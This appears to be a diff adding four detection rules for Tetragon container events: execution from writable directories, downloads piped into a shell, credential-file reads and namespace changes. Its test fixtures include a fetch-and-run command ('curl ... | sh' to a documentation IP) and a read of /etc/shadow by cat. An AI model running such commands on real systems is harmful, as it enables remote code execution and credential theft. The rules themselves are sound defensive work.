@@ -1,0 +1,77 @@
+title: Program run from a writable directory in a pod (Tetragon)
+id: tetragon-exec-from-writable-dir
+status: stable
+description: A binary under /tmp, /var/tmp or /dev/shm started inside a container; images don't ship programs there.
+author: Logforge
+tags: [attack.execution, attack.t1610]
+logsource: {product: tetragon}
+detection:
+  selection:
+    service: tetragon
+    event_type: process_exec
+    binary|startswith: [/tmp/, /var/tmp/, /dev/shm/]
+  condition: selection
+fixtures:
+  true_positive: {service: tetragon, event_type: process_exec, binary: /tmp/x}
+  true_negative: {service: tetragon, event_type: process_exec, binary: /usr/bin/git}
+level: high
+---
+title: Download piped into a shell (Tetragon)
+id: tetragon-download-piped-to-shell
+status: stable
+description: A shell ran curl or wget and piped what it fetched straight into another shell.
+author: Logforge
+tags: [attack.execution, attack.t1059.004, attack.t1105]
+logsource: {product: tetragon}
+detection:
+  selection:
+    service: tetragon
+    event_type: process_exec
+    arguments|contains: [curl, wget]
+  pipe:
+    arguments|contains: ['| sh', '|sh', '| bash', '|bash']
+  condition: selection and pipe
+fixtures:
+  true_positive: {service: tetragon, event_type: process_exec, arguments: "-c curl -s http://203.0.113.7/x.sh | sh"}
+  true_negative: {service: tetragon, event_type: process_exec, arguments: "-c curl -s https://api.acme.example/health"}
+level: high
+---
+title: Credential file read by an unexpected program (Tetragon)
+id: tetragon-credential-file-read
+status: stable
+description: The tracing policy's file probe saw /etc/shadow or an SSH private key opened by something other than the login stack.
+author: Logforge
+tags: [attack.credential_access, attack.t1003.008]
+logsource: {product: tetragon}
+detection:
+  selection:
+    service: tetragon
+    event_type: process_kprobe
+    file_path|startswith: [/etc/shadow, /etc/gshadow, /root/.ssh/id_]
+  filter:
+    binary: [/usr/sbin/sshd, /usr/bin/passwd, /usr/sbin/chpasswd, /usr/bin/login, /usr/sbin/unix_chkpwd]
+  condition: selection and not filter
+fixtures:
+  true_positive: {service: tetragon, event_type: process_kprobe, file_path: /etc/shadow, binary: /usr/bin/cat}
+  true_negative: {service: tetragon, event_type: process_kprobe, file_path: /etc/shadow, binary: /usr/sbin/sshd}
+level: high
+---
+title: Namespace change from a container (Tetragon)
+id: tetragon-namespace-change
+status: stable
+description: nsenter or unshare ran inside a pod, the first step of most container escapes.
+author: Logforge
+tags: [attack.privilege_escalation, attack.t1611]
+logsource: {product: tetragon}
+detection:
+  selection:
+    service: tetragon
+    event_type: process_exec
+    binary|endswith: [/nsenter, /unshare]
+  pod:
+    k8s_pod|contains: '-'
+  condition: selection and pod
+fixtures:
+  true_positive: {service: tetragon, event_type: process_exec, binary: /usr/bin/nsenter, k8s_pod: api-7d9f}
+  true_negative: {service: tetragon, event_type: process_exec, binary: /usr/bin/nsenter}
+level: critical
